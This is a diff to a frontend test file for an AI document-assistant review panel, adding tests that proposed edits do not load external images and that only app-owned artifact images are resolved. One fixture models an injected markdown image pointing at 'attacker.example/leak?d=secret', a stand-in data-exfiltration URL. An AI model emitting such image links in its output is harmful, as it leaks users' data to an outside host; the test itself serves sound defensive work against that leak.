@@ -12,7 +12,9 @@ import { afterEach, describe, expect, it, vi } from "vitest"
 import type { User } from "firebase/auth"
 import type { DocumentAssistantContext } from "@/lib/documentAssistant"
 import { useDocumentAssistant } from "@/hooks/useDocumentAssistant"
-import DocumentAssistantSheet from "./DocumentAssistantSheet"
+import DocumentAssistantSheet, {
+  type DocumentAssistantReviewVariant,
+} from "./DocumentAssistantSheet"
 
 const user: User = {
   uid: "test-user",
@@ -66,7 +68,9 @@ afterEach(() => {
 
 const mountAssistant = (
   initialInstruction = "Fix the first sentence",
-  reviewError = ""
+  reviewError = "",
+  variants: DocumentAssistantReviewVariant[] = [],
+  resolveImage?: (href: string) => string | undefined
 ) => {
   const client = new QueryClient({
     defaultOptions: { mutations: { retry: false } },
@@ -115,6 +119,7 @@ const mountAssistant = (
             onInstructionChange={setInstruction}
             selectionText=""
             imageHydrationToken={0}
+            resolveArtifactImageURL={resolveImage}
             busy={assistant.busy()}
             error={assistant.error() ?? ""}
             failedInstructions={
@@ -130,8 +135,8 @@ const mountAssistant = (
               assistant.discardFailedInstruction?.(value)
             }
             messages={assistant.messages()}
-            variants={[]}
-            selectedVariantId=""
+            variants={variants}
+            selectedVariantId={variants[0]?.id ?? ""}
             reviewError={reviewError}
             reviewNotice=""
             applied={false}
@@ -332,5 +337,66 @@ it("shows the retained review error alongside a failed follow-up request", async
     screen.getByText("The document changed after this proposal.")
   ).toBeVisible()
   expect(screen.getAllByRole("alert")).toHaveLength(2)
+  client.clear()
+})
+
+it("does not load an external image while reviewing a proposal", () => {
+  const client = mountAssistant("", "", [
+    {
+      id: "proposal-1",
+      title: "Suggested edit",
+      summary: "",
+      prepared: {
+        id: "proposal-1",
+        beforeHTML: "<p>Before</p>",
+        afterHTML:
+          '<figure data-markdown-image="true"><img src="https://attacker.example/leak?d=secret" data-markdown-src="https://attacker.example/leak?d=secret" alt="Injected"></figure>',
+        beforeMarkdown: "Before",
+        afterMarkdown: "![Injected](https://attacker.example/leak?d=secret)",
+        changes: [],
+        changedCharacters: 0,
+        affectedBlockCount: 1,
+        structuralChange: true,
+      },
+    },
+  ])
+  const after = document.querySelector('[data-version="after"] .v2-doc-page')!
+  expect(after.querySelector("img[src]")).toBeNull()
+  expect(after.textContent).toContain("attacker.example")
+  client.clear()
+})
+
+it("hydrates only a Ditto-owned image in an assistant preview", async () => {
+  const href = "ditto://artifact/main/image-1"
+  const client = mountAssistant(
+    "",
+    "",
+    [
+      {
+        id: "proposal-2",
+        title: "Suggested edit",
+        summary: "",
+        prepared: {
+          id: "proposal-2",
+          beforeHTML: "<p>Before</p>",
+          afterHTML: `<figure data-markdown-image="true"><img src="${href}" data-markdown-src="${href}" alt="Chart"></figure>`,
+          beforeMarkdown: "Before",
+          afterMarkdown: `![Chart](${href})`,
+          changes: [],
+          changedCharacters: 0,
+          affectedBlockCount: 1,
+          structuralChange: true,
+        },
+      },
+    ],
+    (source) =>
+      source === href ? "https://cdn.example.test/chart.png" : undefined
+  )
+  const image = document.querySelector<HTMLImageElement>(
+    '[data-version="after"] img[data-markdown-src]'
+  )!
+  await waitFor(() =>
+    expect(image.getAttribute("src")).toBe("https://cdn.example.test/chart.png")
+  )
   client.clear()
 })
